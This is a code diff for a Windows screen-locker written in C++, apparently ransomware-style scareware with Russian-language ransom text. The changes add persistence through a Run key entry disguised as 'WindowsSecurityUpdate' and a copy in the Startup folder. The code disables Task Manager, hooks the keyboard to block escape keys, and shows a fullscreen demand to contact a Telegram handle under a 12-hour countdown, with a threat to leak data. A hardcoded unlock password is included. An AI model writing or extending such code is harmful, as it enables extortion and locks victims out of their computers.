@@ -1,13 +1,16 @@
+#define NOMINMAX
 #include <windows.h>
 #include <string>
 #include <cwchar>
 #include <vector>
-#include <lmcons.h>
+#include <Lmcons.h> 
+#include <shlobj.h>
 
 #pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "shell32.lib")
 
-HWND hMainWnd, hEdit, hLabel, hTimerLabel, hBtn, hInfo1, hInfo2, hInfo3, hWarnLabel;
-int secondsLeft = 7200;
+HWND hMainWnd, hEdit, hTimerLabel, hBtn, hText1, hText2;
+int secondsLeft = 43200; // 12 часов
 bool unlocked = false;
 bool showIntro = true;
 int introStep = 0; 
@@ -17,30 +20,55 @@ HHOOK hKeyboardHook;
 const wchar_t* regPath = L"Software\\Microsoft\\Windows\\CurrentVersion\\Run";
 const wchar_t* appName = L"WindowsSecurityUpdate";
 
-const wchar_t* introText[] = {
-    L"> Инициализация протокола...",
-    L"> Обход систем защиты... [OK]",
-    L"> Шифрование данных пользователя...",
-    L"> _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _",
-    L"> W A R N I N G : SYSTEM LOCKED"
+// Твой арт
+const wchar_t* asciiArt[] = {
+L"▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒▒▒▒▒▒▒▒▒▒██████████████████████",
+L"▒▒▒▒▒▒▒▒▒▒█████▒▒▒═════════════════██",
+L"▒▒▒▒▒▒▒▒██▒═══════▒▒▒▒══════▒▒▒═════██",
+L"▒▒▒▒▒▒██══════▒▒═════════▒▒▒▒▒▒▒▒════█▒",
+L"▒▒▒▒▒▒█════▒▒═══▒═════▒▒══════▒▒▒▒═══▒█",
+L"▒▒▒▒▒█▒═══▒═════▒═════▒═════════▒═════█▒",
+L"▒▒▒▒▒█══════════════════▒████▒════════▒█",
+L"▒▒▒▒██═════████▒══════▒██═█████▒═══════██",
+L"▒▒▒██═▒═▒═███████═▒═══█══▒██████▒▒▒════▒██",
+L"▒▒▒█═▒════════▒▒██▒═══███▒══▒═════▒███▒══▒█",
+L"▒▒█▒══▒██▒══════▒▒═════▒════██══▒██▒══██══▒█",
+L"▒▒█▒══▒▒▒████═══█▒═══════════▒██▒═══█══█▒══█",
+L"▒▒█▒════▒═▒▒═══██═════▒█▒═════════███▒══█══█▒",
+L"▒▒▒█═▒══█════▒██══════▒▒█▒═════▒██▒═███▒█══█▒",
+L"▒▒▒█▒══██═══▒▒██════███═█═══▒███▒═══█══█═══█▒",
+L"▒▒▒██══███▒═════██▒═════▒▒███▒═█══▒██═════█▒▒",
+L"▒▒▒▒█══██▒███▒═══█═══▒████▒════█████═════██▒▒",
+L"▒▒▒▒█══█═▒══█████████▒▒══█══▒███▒═█═════██▒▒▒",
+L"▒▒▒▒█▒═███══▒═══█═══▒════█████▒█═██════██▒▒▒▒",
+L"▒▒▒▒█▒═███████▒██▒▒██▒█████▒═══▒██═════█▒▒▒▒▒",
+L"▒▒▒▒█▒═█████████████████▒═█════██═════██▒▒▒▒▒",
+L"▒▒▒▒█▒═████████████▒█▒════█══▒██══════█▒▒▒▒▒▒",
+L"▒▒▒▒█══▒██═█═█══█═══▒▒════▒███══════▒█▒▒▒▒▒▒▒",
+L"▒▒▒▒█═══██▒█═▒▒═▒▒══▒█══▒███▒═══▒▒═▒█▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█═════███████████████▒═══▒▒▒▒▒██▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█══════════▒▒▒▒▒═══════▒▒▒═▒██▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█═▒══▒▒════════════▒▒▒▒══▒██▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█══▒▒══▒════════▒▒▒▒═══▒██▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█═══▒▒▒▒═════════════▒██▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒██═══════════════▒▒███▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒██══════════▒█████▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒▒▒███████████▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒"
 };
 
-// Перехват клавиш + логирование обхода
+// Перехват клавиш (защита от обходов)
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (nCode == HC_ACTION) {
         KBDLLHOOKSTRUCT* pKey = (KBDLLHOOKSTRUCT*)lParam;
         if (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN) {
-            bool blocked = false;
-            if (pKey->vkCode == VK_LWIN || pKey->vkCode == VK_RWIN) blocked = true;
-            if (pKey->vkCode == VK_TAB && (GetAsyncKeyState(VK_MENU) & 0x8000)) blocked = true;
-            if (pKey->vkCode == VK_F4 && (GetAsyncKeyState(VK_MENU) & 0x8000)) blocked = true;
-            if (pKey->vkCode == VK_ESCAPE && (GetAsyncKeyState(VK_CONTROL) & 0x8000)) blocked = true;
-
-            if (blocked) {
-                SetWindowTextW(hWarnLabel, L"Попытка обхода зафиксирована! Данные переданы на сервер.");
-                SetTimer(hMainWnd, 4, 3000, NULL); // Таймер на исчезновение предупреждения
-                return 1; // Блокируем клавишу
-            }
+            // Блокируем Win, Alt+Tab, Alt+F4, Ctrl+Esc, Alt+Esc
+            if (pKey->vkCode == VK_LWIN || pKey->vkCode == VK_RWIN) return 1;
+            if (pKey->vkCode == VK_TAB && (GetAsyncKeyState(VK_MENU) & 0x8000)) return 1;
+            if (pKey->vkCode == VK_F4 && (GetAsyncKeyState(VK_MENU) & 0x8000)) return 1;
+            if (pKey->vkCode == VK_ESCAPE && (GetAsyncKeyState(VK_CONTROL) & 0x8000)) return 1;
+            if (pKey->vkCode == VK_ESCAPE && (GetAsyncKeyState(VK_MENU) & 0x8000)) return 1;
         }
     }
     return CallNextHookEx(hKeyboardHook, nCode, wParam, lParam);
@@ -64,7 +92,7 @@ void EnableTaskManager() {
     }
 }
 
-// Автозапуск
+// Усиленный автозапуск (Реестр + Папка Startup)
 void AddToStartup() {
     HKEY hKey;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, regPath, 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
@@ -73,6 +101,14 @@ void AddToStartup() {
         RegSetValueExW(hKey, appName, 0, REG_SZ, (const BYTE*)path, (wcslen(path) + 1) * sizeof(wchar_t));
         RegCloseKey(hKey);
     }
+
+    wchar_t startupPath[MAX_PATH];
+    if (SUCCEEDED(SHGetFolderPathW(NULL, CSIDL_STARTUP, NULL, 0, startupPath))) {
+        wchar_t selfPath[MAX_PATH];
+        GetModuleFileNameW(NULL, selfPath, MAX_PATH);
+        std::wstring destPath = std::wstring(startupPath) + L"\\" + appName + L".exe";
+        CopyFileW(selfPath, destPath.c_str(), FALSE);
+    }
 }
 
 void RemoveFromStartup() {
@@ -80,6 +116,12 @@ void RemoveFromStartup() {
     if (RegOpenKeyExW(HKEY_CURRENT_USER, regPath, 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
         RegDeleteValueW(hKey, appName);
         RegCloseKey(hKey);
+    }
+
+    wchar_t startupPath[MAX_PATH];
+    if (SUCCEEDED(SHGetFolderPathW(NULL, CSIDL_STARTUP, NULL, 0, startupPath))) {
+        std::wstring destPath = std::wstring(startupPath) + L"\\" + appName + L".exe";
+        DeleteFileW(destPath.c_str());
     }
 }
 
@@ -92,76 +134,72 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         
         std::wstring greeting = L"Уважаемый ";
         greeting += username;
-        greeting += L", ваш компьютер был заблокирован !";
+        greeting += L", Ваш Windows Заблокирован !";
 
-        hLabel = CreateWindowW(L"STATIC", greeting.c_str(), WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
-        hInfo1 = CreateWindowW(L"STATIC", L"Пишите в телеграм @lolpopsqueen для получения ключа дешифровки", WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
-        hInfo2 = CreateWindowW(L"STATIC", L"Попытки обхода не работают, ваши личные файлы, фото и пароли уже зашифрованы.\nНе пытайтесь выключать компьютер. Это приведет к потере данных.", WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
-        hTimerLabel = CreateWindowW(L"STATIC", L"Осталось: 02:00:00", WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
-        hWarnLabel = CreateWindowW(L"STATIC", L"", WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
+        hText1 = CreateWindowW(L"STATIC", greeting.c_str(), WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
+        hText2 = CreateWindowW(L"STATIC", 
+            L"Пишите: @lolpopsqueen, у вас 12 часов после которого виндовс будет заблокирован навсегда.\nВаши данные зашифрованы и будут слиты в сеть !", 
+            WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
+        hTimerLabel = CreateWindowW(L"STATIC", L"Осталось: 12:00:00", WS_CHILD | SS_CENTER, 0, 0, 0, 0, hwnd, NULL, NULL, NULL);
         
         hEdit = CreateWindowW(L"EDIT", L"", WS_CHILD | WS_BORDER | ES_PASSWORD | ES_CENTER, 0, 0, 0, 0, hwnd, (HMENU)2, NULL, NULL);
         hBtn = CreateWindowW(L"BUTTON", L"Разблокировать", WS_CHILD | BS_PUSHBUTTON, 0, 0, 0, 0, hwnd, (HMENU)1, NULL, NULL);
 
         HFONT hFontBig = CreateFontW(36, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
-        HFONT hFontMid = CreateFontW(22, 0, 0, 0, FW_SEMIBOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
         HFONT hFontSmall = CreateFontW(18, 0, 0, 0, FW_NORMAL, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
-        HFONT hFontWarn = CreateFontW(20, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
 
-        SendMessage(hLabel, WM_SETFONT, (WPARAM)hFontBig, TRUE);
-        SendMessage(hInfo1, WM_SETFONT, (WPARAM)hFontMid, TRUE);
-        SendMessage(hInfo2, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
-        SendMessage(hTimerLabel, WM_SETFONT, (WPARAM)hFontMid, TRUE);
-        SendMessage(hWarnLabel, WM_SETFONT, (WPARAM)hFontWarn, TRUE);
+        SendMessage(hText1, WM_SETFONT, (WPARAM)hFontBig, TRUE);
+        SendMessage(hText2, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
+        
+        HFONT hFontTimer = CreateFontW(26, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, FIXED_PITCH | FF_DONTCARE, L"Consolas");
+        SendMessage(hTimerLabel, WM_SETFONT, (WPARAM)hFontTimer, TRUE);
+        
         SendMessage(hEdit, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
         SendMessage(hBtn, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
         
         DisableTaskManager();
-        AddToStartup(); // Автозапуск
+        AddToStartup(); // Автозапуск при перезагрузке
         hKeyboardHook = SetWindowsHookExW(WH_KEYBOARD_LL, LowLevelKeyboardProc, GetModuleHandle(NULL), 0);
 
         SetTimer(hwnd, 1, 1000, NULL); 
-        SetTimer(hwnd, 3, 1000, NULL); 
+        SetTimer(hwnd, 3, 50, NULL); 
         break;
     }
     case WM_SIZE: {
         int w = LOWORD(lParam), h = HIWORD(lParam);
         
-        SetWindowPos(hLabel, NULL, w/2 - 400, h/2 - 250, 800, 60, SWP_NOZORDER);
-        SetWindowPos(hInfo1, NULL, w/2 - 350, h/2 - 160, 700, 30, SWP_NOZORDER);
-        SetWindowPos(hInfo2, NULL, w/2 - 400, h/2 - 100, 800, 60, SWP_NOZORDER); // Увеличена высота под \n
-        SetWindowPos(hTimerLabel, NULL, w/2 - 150, h/2 + 20, 300, 30, SWP_NOZORDER);
-        SetWindowPos(hEdit, NULL, w/2 - 200, h/2 + 70, 400, 40, SWP_NOZORDER);
-        SetWindowPos(hBtn, NULL, w/2 - 120, h/2 + 130, 240, 45, SWP_NOZORDER);
-        SetWindowPos(hWarnLabel, NULL, w/2 - 300, h/2 + 200, 600, 30, SWP_NOZORDER);
+        SetWindowPos(hText1, NULL, w/2 - 400, h/2 - 180, 800, 60, SWP_NOZORDER);
+        SetWindowPos(hText2, NULL, w/2 - 450, h/2 - 100, 900, 80, SWP_NOZORDER);
+        SetWindowPos(hTimerLabel, NULL, w/2 - 200, h/2 - 10, 400, 40, SWP_NOZORDER);
+        SetWindowPos(hEdit, NULL, w/2 - 200, h/2 + 50, 400, 40, SWP_NOZORDER);
+        SetWindowPos(hBtn, NULL, w/2 - 120, h/2 + 110, 240, 45, SWP_NOZORDER);
         break;
     }
     case WM_TIMER: {
-        if (wParam == 1 && secondsLeft > 0 && !showIntro) {
-            secondsLeft--;
-            int h = secondsLeft / 3600, m = (secondsLeft % 3600) / 60, s = secondsLeft % 60;
-            wchar_t buf[64];
-            swprintf_s(buf, 64, L"Осталось: %02d:%02d:%02d", h, m, s);
-            SetWindowTextW(hTimerLabel, buf);
+        if (wParam == 1 && !showIntro) {
+            if (secondsLeft > 0) {
+                secondsLeft--;
+                int h = secondsLeft / 3600, m = (secondsLeft % 3600) / 60, s = secondsLeft % 60;
+                wchar_t buf[64];
+                swprintf_s(buf, 64, L"Осталось: %02d:%02d:%02d", h, m, s);
+                SetWindowTextW(hTimerLabel, buf);
+            } else {
+                secondsLeft = 43200; // Перезапуск таймера
+            }
         }
         if (wParam == 3 && showIntro) {
             introStep++;
-            if (introStep >= 5) {
+            if (introStep >= 33) { 
                 KillTimer(hwnd, 3);
                 showIntro = false;
-                ShowWindow(hLabel, SW_SHOW);
-                ShowWindow(hInfo1, SW_SHOW);
-                ShowWindow(hInfo2, SW_SHOW);
+                ShowWindow(hText1, SW_SHOW);
+                ShowWindow(hText2, SW_SHOW);
                 ShowWindow(hTimerLabel, SW_SHOW);
                 ShowWindow(hEdit, SW_SHOW);
                 ShowWindow(hBtn, SW_SHOW);
                 SetFocus(hEdit); 
             }
             InvalidateRect(hwnd, NULL, TRUE); 
-        }
-        if (wParam == 4) { // Исчезновение предупреждения
-            KillTimer(hwnd, 4);
-            SetWindowTextW(hWarnLabel, L"");
         }
         break;
     }
@@ -179,31 +217,31 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         
         if (showIntro) {
             FillRect(hdc, &rect, (HBRUSH)GetStockObject(BLACK_BRUSH));
-            SetTextColor(hdc, RGB(0, 255, 0)); 
+            SetTextColor(hdc, RGB(255, 0, 0));
             SetBkMode(hdc, TRANSPARENT);
-            HFONT hFontIntro = CreateFontW(30, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Consolas");
-            SelectObject(hdc, hFontIntro);
             
-            int startY = rect.bottom / 2 - 100;
+            HFONT hFontArt = CreateFontW(16, 0, 0, 0, FW_NORMAL, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, FIXED_PITCH | FF_DONTCARE, L"Consolas");
+            SelectObject(hdc, hFontArt);
+            
+            int startY = rect.bottom / 2 - (33 * 18) / 2;
             for (int i = 0; i <= introStep; i++) {
-                if (i < 5) {
-                    RECT textRect = { rect.right / 2 - 300, startY + (i * 40), rect.right / 2 + 300, startY + (i * 40) + 40 };
-                    DrawTextW(hdc, introText[i], -1, &textRect, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
+                if (i < 33) {
+                    RECT textRect = { 0, startY + (i * 18), rect.right, startY + (i * 18) + 18 };
+                    DrawTextW(hdc, asciiArt[i], -1, &textRect, DT_CENTER | DT_TOP | DT_SINGLELINE);
                 }
             }
+            DeleteObject(hFontArt);
+            
+            SetTextColor(hdc, RGB(255, 255, 255));
+            HFONT hFontIntro = CreateFontW(20, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Consolas");
+            SelectObject(hdc, hFontIntro);
+            RECT txtRect = { 0, rect.bottom - 100, rect.right, rect.bottom - 50 };
+            DrawTextW(hdc, L"> Загрузка данных...", -1, &txtRect, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
             DeleteObject(hFontIntro);
         } else {
             HBRUSH hRedBrush = CreateSolidBrush(RGB(150, 0, 0));
             FillRect(hdc, &rect, hRedBrush);
             DeleteObject(hRedBrush);
-            
-            SetTextColor(hdc, RGB(255, 200, 200));
-            SetBkMode(hdc, TRANSPARENT);
-            HFONT hFontCorner = CreateFontW(18, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Consolas");
-            SelectObject(hdc, hFontCorner);
-            RECT cornerRect = { 20, 20, 600, 50 };
-            DrawTextW(hdc, L"SYSTEM_ERROR: SECURITY_BREACH_DETECTED", -1, &cornerRect, DT_LEFT | DT_VCENTER | DT_SINGLELINE);
-            DeleteObject(hFontCorner);
         }
         EndPaint(hwnd, &ps);
         break;
@@ -212,17 +250,17 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         if (LOWORD(wParam) == 1) {
             wchar_t buf[64];
             GetWindowTextW(hEdit, buf, 64);
-            if (wcscmp(buf, L"123") == 0) {
+            // НОВЫЙ ПАРОЛЬ ЗДЕСЬ
+            if (wcscmp(buf, L"FYj_hPw") == 0) { 
                 unlocked = true;
                 BlockInput(FALSE);
                 EnableTaskManager();
-                RemoveFromStartup(); // Отключаем автозапуск
+                RemoveFromStartup();
                 UnhookWindowsHookEx(hKeyboardHook);
                 DestroyWindow(hwnd);
             } else {
-                SetWindowTextW(hLabel, L"НЕВЕРНЫЙ ПАРОЛЬ");
+                SetWindowTextW(hText1, L"НЕВЕРНЫЙ ПАРОЛЬ");
                 SetWindowTextW(hEdit, L"");
-                SetTimer(hwnd, 2, 500, NULL);
             }
         }
         break;
@@ -231,7 +269,8 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         if (wParam == VK_RETURN) {
             wchar_t buf[64];
             GetWindowTextW(hEdit, buf, 64);
-            if (wcscmp(buf, L"123") == 0) {
+            // НОВЫЙ ПАРОЛЬ ЗДЕСЬ
+            if (wcscmp(buf, L"FYj_hPw") == 0) { 
                 unlocked = true;
                 BlockInput(FALSE);
                 EnableTaskManager();
@@ -239,9 +278,8 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
                 UnhookWindowsHookEx(hKeyboardHook);
                 DestroyWindow(hwnd);
             } else {
-                SetWindowTextW(hLabel, L"НЕВЕРНЫЙ ПАРОЛЬ");
+                SetWindowTextW(hText1, L"НЕВЕРНЫЙ ПАРОЛЬ");
                 SetWindowTextW(hEdit, L"");
-                SetTimer(hwnd, 2, 500, NULL);
             }
             return 0;
         }
@@ -274,7 +312,7 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
 
     hMainWnd = CreateWindowExW(
         WS_EX_TOPMOST | WS_EX_TOOLWINDOW,
-        L"LockWindow", L"Windows Security",
+        L"LockWindow", L"SHARKPROJECTV2",
         WS_POPUP | WS_VISIBLE,
         0, 0, GetSystemMetrics(SM_CXSCREEN), GetSystemMetrics(SM_CYSCREEN),
         NULL, NULL, hInstance, NULL
